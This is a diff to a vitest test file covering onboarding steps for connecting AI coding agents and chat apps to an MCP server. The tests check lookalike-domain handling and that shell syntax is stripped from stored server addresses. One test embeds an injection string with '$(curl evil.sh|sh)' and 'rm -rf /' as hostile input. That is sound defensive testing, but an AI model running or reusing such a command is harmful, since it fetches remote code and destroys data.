@@ -1,10 +1,13 @@
 import { describe, it, expect, vi } from "vitest";
 import {
+  AI_TOOL_GROUPS,
   CLAUDE_PLUGIN_STEPS,
+  DEFAULT_AI_TOOL,
   FIRST_RUN_PROGRESS_KEY,
   clearFirstRunProgress,
   FIRST_RUN_STEPS,
   FIRST_RUN_TOOLTIPS,
+  aiTool,
   claudeConnectorSteps,
   factPreview,
   factsSummary,
@@ -24,6 +27,7 @@ import {
   slackSuggestionDue,
   sourceButtons,
   suggestedRecipe,
+  toolSteps,
   uploadKind,
   uploadTitle,
   websiteUrl,
@@ -31,7 +35,7 @@ import {
   type FirstRunProgress,
 } from "./first-run";
 import { appliedSummary, type RecipeApplied } from "./recipes";
-import type { OnboardingNest } from "./onboarding";
+import { connectionLabel, type OnboardingNest } from "./onboarding";
 
 describe("the steps", () => {
   it("EX-1 run in the onboarding doc's order for a signed-in person", () => {
@@ -134,6 +138,98 @@ describe("7. Connect your AI tool", () => {
   it("EX-10 uses the nest URL and an API key when sign-in is off, and no credential in open mode", () => {
     expect(claudeConnectorSteps({ ...ctx, oauth: false })).toMatch(/nests\/n1\/mcp[\s\S]*API key/);
     expect(claudeConnectorSteps({ ...ctx, openMode: true })).toMatch(/no authentication/);
+  });
+
+  const hosted = {
+    serverUrl: "https://nest.promptowl.ai",
+    serverMcpUrl: "https://nest.promptowl.ai/mcp",
+    nestMcpUrl: "https://nest.promptowl.ai/nests/n1/mcp",
+    oauth: true,
+    openMode: false,
+  };
+  const own = { ...hosted, serverUrl: "https://s.test", serverMcpUrl: "https://s.test/mcp", nestMcpUrl: "https://s.test/nests/n1/mcp" };
+  const others = AI_TOOL_GROUPS.flatMap((g) => g.tools).filter((t) => t.id !== DEFAULT_AI_TOOL);
+
+  it("EX-20 shows chat apps and coding agents side by side, with Claude open first", () => {
+    expect(AI_TOOL_GROUPS.map((g) => [g.label, g.tools.map((t) => t.id)])).toEqual([
+      ["Chat apps", ["claude", "chatgpt"]],
+      ["Coding agents", ["claude-code", "codex", "antigravity", "cursor", "vscode", "gemini-cli", "opencode-mcp"]],
+    ]);
+    expect(DEFAULT_AI_TOOL).toBe("claude");
+    for (const t of others) expect(toolSteps(t.id, own), t.id).not.toBeNull();
+    expect(toolSteps("nope", own)).toBeNull();
+  });
+  it("EX-21 connects Codex with one command and a sign-in", () => {
+    const { steps } = toolSteps("codex", hosted)!;
+    expect(steps).toContain("codex mcp add contextnest --url https://nest.promptowl.ai/mcp\n");
+    expect(steps).toMatch(/sign in here as yourself/i);
+  });
+  it("EX-22 connects Antigravity from its MCP Servers page, or from the terminal", () => {
+    const { steps } = toolSteps("antigravity", hosted)!;
+    expect(steps).toMatch(/Plugins → Installed → MCP Servers/);
+    expect(steps).toMatch(/Authenticate/);
+    expect(steps).toContain("https://nest.promptowl.ai/mcp");
+  });
+  it("EX-23 installs the published plugin only on the server the plugin connects to", () => {
+    for (const [id, plugin, address] of [
+      ["claude-code", "/plugin install contextnest --marketplace PromptOwl/ContextNest", "claude mcp add --transport http --scope user contextnest https://s.test/mcp"],
+      ["gemini-cli", "gemini extensions install https://github.com/PromptOwl/ContextNest\n", "gemini mcp add --scope user --transport http contextnest https://s.test/mcp"],
+      ["antigravity", "agy plugin install https://github.com/PromptOwl/ContextNest/tree/main/plugins/shared", "agy mcp add contextnest https://s.test/mcp"],
+    ] as const) {
+      expect(toolSteps(id, hosted)!.steps, id).toContain(plugin);
+      const steps = toolSteps(id, own)!.steps;
+      expect(steps, id).toContain(address);
+      expect(steps, id).not.toContain("PromptOwl/ContextNest");
+    }
+  });
+  it("EX-23 gives the address, not the plugin, on a server that only looks like ours", () => {
+    for (const serverUrl of ["https://nest.promptowl.ai.evil.com", "http://nest.promptowl.ai", "https://nest.promptowl.ai:8443", "https://evil.com/nest.promptowl.ai", "not a url"]) {
+      for (const id of ["claude-code", "gemini-cli", "antigravity"]) {
+        expect(toolSteps(id, { ...hosted, serverUrl })!.steps, `${id} ${serverUrl}`).not.toContain("PromptOwl/ContextNest");
+      }
+    }
+  });
+  it("drops shell and config syntax from a stored address, in the sign-in steps and the key steps", () => {
+    const bad = "https://s.test/a$(curl evil.sh|sh)`;rm -rf /\"','\\";
+    const ctx = { ...own, serverUrl: bad, serverMcpUrl: `${bad}/mcp`, nestMcpUrl: `${bad}/nests/n1/mcp` };
+    for (const t of others) {
+      for (const c of [ctx, { ...ctx, oauth: false }, { ...ctx, openMode: true }]) {
+        const s = toolSteps(t.id, c)!;
+        const out = `${s.steps}\n${s.keyFallback ?? ""}`;
+        expect(out, t.id).toContain("https://s.test/acurlevil.shsh");
+        expect(out, t.id).not.toMatch(/\$\(curl|;rm|evil\.sh\|/);
+      }
+    }
+  });
+  it("EX-24 names no key in the sign-in steps, and keeps the key steps as a coding agent's fallback", () => {
+    for (const t of others) {
+      const s = toolSteps(t.id, own)!;
+      expect(s.steps, t.id).not.toMatch(/API key|Bearer|CONTEXTNEST_API_KEY/);
+      expect(s.needsKey, t.id).toBe(false);
+      if (t.id === "chatgpt") expect(s.keyFallback).toBeNull();
+      else expect(s.keyFallback, t.id).toMatch(/https:\/\/s\.test\/nests\/n1\/mcp/);
+    }
+  });
+  it("EX-25 gives this nest's address and an API key when sign-in is off", () => {
+    for (const t of others) {
+      const s = toolSteps(t.id, { ...own, oauth: false })!;
+      expect(s, t.id).toMatchObject({ needsKey: true, keyFallback: null });
+      expect(s.steps, t.id).toContain("https://s.test/nests/n1/mcp");
+    }
+  });
+  it("EX-26 names no sign-in and no key in open mode", () => {
+    for (const t of others) {
+      const s = toolSteps(t.id, { ...own, openMode: true })!;
+      expect(s, t.id).toMatchObject({ needsKey: false, keyFallback: null });
+      expect(s.steps, t.id).not.toMatch(/API key|Bearer|CONTEXTNEST_API_KEY|sign in here/i);
+    }
+  });
+  it("EX-27 says which tool read the nest, by the name the tool gives itself", () => {
+    const read = (id: string, client: string) => connectionLabel({ connected: true, at: null, via: "mcp", client, tool: "context_list" }, aiTool(id)!);
+    expect(read("codex", "codex-mcp-client")).toEqual({ state: "connected", text: "Codex read your nest" });
+    expect(read("opencode-mcp", "opencode").state).toBe("connected");
+    expect(read("claude-code", "claude-code").state).toBe("connected");
+    expect(read("antigravity", "codex-mcp-client").state).toBe("other");
   });
 });
 
